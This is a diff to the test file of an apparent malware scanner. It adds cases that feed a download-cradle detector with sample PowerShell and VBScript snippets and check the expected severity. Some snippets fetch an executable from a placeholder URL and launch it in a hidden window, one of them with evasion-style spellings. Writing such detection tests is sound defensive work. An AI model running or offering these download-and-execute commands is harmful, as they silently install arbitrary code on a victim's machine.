@@ -113,6 +113,58 @@ CASES = [
         f"(New-Object Net.WebClient).DownloadFile('{URL}','a')",
         Sev.MEDIUM,
     ),
+    (
+        s004.scr_download_cradle,
+        T.PS1,
+        f"$w.DownloadFile('{URL}', \"$env:APPDATA\\s.exe\")\n"
+        'Start-Process "$env:APPDATA\\s.exe" -WindowStyle Hidden',
+        Sev.HIGH,
+    ),
+    (
+        s004.scr_download_cradle,
+        T.PS1,
+        f"iwr {URL} -OutFile a.exe\nsaps a.exe -wi h",
+        Sev.HIGH,
+    ),
+    (
+        s004.scr_download_cradle,
+        T.VBS,
+        'Set x = CreateObject("MSXML2.XMLHTTP")\nsh.Run "c:\\t\\a.exe", 0, False',
+        Sev.HIGH,
+    ),
+    (  # installer pattern: visible msiexec stays medium
+        s004.scr_download_cradle,
+        T.PS1,
+        f"Invoke-WebRequest -Uri '{URL}' -OutFile $i\n"
+        'Start-Process -FilePath msiexec.exe -ArgumentList "/i $i /qn" -Wait',
+        Sev.MEDIUM,
+    ),
+    (s004.scr_download_cradle, T.PS1, "Start-Process a.exe -WindowStyle Hidden", None),
+    (  # managed deployment: hidden msiexec stays medium
+        s004.scr_download_cradle,
+        T.PS1,
+        f"iwr {URL} -OutFile $m\n"
+        "Start-Process msiexec -ArgumentList '/i $m /qn' -WindowStyle Hidden",
+        Sev.MEDIUM,
+    ),
+    (  # evasion spellings still escalate
+        s004.scr_download_cradle,
+        T.PS1,
+        f"iwr {URL} -OutFile $p\n$i.WindowStyle = 'Hidden'; Start-Process $p -WindowStyle:Hidden",
+        Sev.HIGH,
+    ),
+    (  # WSH: third argument (bWaitOnReturn) is not the window style
+        s004.scr_download_cradle,
+        T.VBS,
+        'Set x = CreateObject("MSXML2.XMLHTTP")\nWshShell.Run "notepad", 1, 0',
+        Sev.MEDIUM,
+    ),
+    (  # Python .run(..., 0) is not WSH
+        s004.scr_download_cradle,
+        T.PY,
+        f"import urllib.request\nurllib.request.urlopen('{URL}')\nsubprocess.run(['ls'], 0)",
+        Sev.MEDIUM,
+    ),
     (s004.scr_download_cradle, T.JS, "var x = new XMLHttpRequest();", None),
     (
         s004.scr_download_cradle,
@@ -342,3 +394,14 @@ def test_redos_safety_large_input_is_fast() -> None:
     ):
         fn(text_ctx(T.PS1, big))
     assert time.monotonic() - start < 10
+
+
+def test_scr004_hidden_run_scan_is_bounded() -> None:
+    import time
+
+    from malscope.checks.scr.scr_004_download_cradle import hidden_run
+
+    for pad in (".Run " * 1_600_000, "Start-Process x " * 500_000):
+        t0 = time.perf_counter()
+        assert hidden_run(pad) is None
+        assert time.perf_counter() - t0 < 1.5
